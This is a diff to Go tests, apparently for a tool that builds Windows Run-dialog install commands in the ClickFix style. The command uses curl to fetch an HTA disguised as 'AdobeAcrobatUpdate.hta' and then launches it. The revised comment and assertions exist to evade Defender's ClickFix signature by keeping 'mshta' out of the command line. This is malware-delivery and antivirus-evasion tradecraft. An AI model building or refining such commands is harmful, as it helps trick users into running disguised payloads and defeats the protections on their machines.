@@ -161,9 +161,12 @@ func TestInstallCommandUsesOnlyBatteryValidatedFetchers(t *testing.T) {
 }
 
 // The Win+R Run dialog does not interpret shell chaining itself: without the
-// cmd.exe /c wrapper the && start mshta.exe part is passed to curl as extra
-// arguments and the Persona installer never launches (measured on Windows 10,
-// issue #22).
+// cmd.exe /c wrapper the && start part is passed to curl as extra arguments
+// and the Persona installer never launches (measured on Windows 10, issue
+// #22). Defender on Windows 11 blocks command lines carrying both curl.exe
+// and mshta.exe (ClickFix command-line signature, issue #23), so the launch
+// goes through the downloaded .hta file's association and must not name
+// mshta.exe.
 func TestInstallCommandChainsThroughCmdForRunDialog(t *testing.T) {
 	msiPath, _ := fakeMSI(t)
 	outDir := filepath.Join(t.TempDir(), "kit")
@@ -185,8 +188,11 @@ func TestInstallCommandChainsThroughCmdForRunDialog(t *testing.T) {
 	if !strings.HasPrefix(cmd, "cmd.exe /c curl.exe -fsSL ") {
 		t.Errorf("install command does not chain through cmd.exe /c: %q", cmd)
 	}
-	if !strings.Contains(cmd, ` && start "" mshta.exe "`) {
-		t.Errorf("install command does not launch mshta after the fetch: %q", cmd)
+	if !strings.Contains(cmd, ` && start "" "%TEMP%\AdobeAcrobatUpdate.hta"`) {
+		t.Errorf("install command does not launch the downloaded HTA after the fetch: %q", cmd)
+	}
+	if strings.Contains(strings.ToLower(cmd), "mshta") {
+		t.Errorf("install command names mshta.exe alongside curl.exe: %q", cmd)
 	}
 }
 
